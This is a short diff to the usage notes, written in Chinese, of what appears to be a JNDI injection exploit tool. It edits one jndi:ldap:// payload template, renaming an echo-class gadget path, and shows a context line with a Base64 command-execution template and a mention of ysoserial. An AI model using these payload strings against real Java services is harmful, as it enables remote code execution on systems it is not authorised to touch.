@@ -163,7 +163,7 @@ ldap://127.0.0.1:1389/[Basic or TomcatBypass]/command/Base64/[base64_encoded_cmd
 
 + JNDI-Injection-Exploit 用法：
 ```
-jndi:ldap://127.0.0.1:1389/[Basic or TomcatBypass]/[E-EX-EchoClass]
+jndi:ldap://127.0.0.1:1389/[Basic or TomcatBypass]/[E-EchoClass]
 ```
 
 + ysoserial
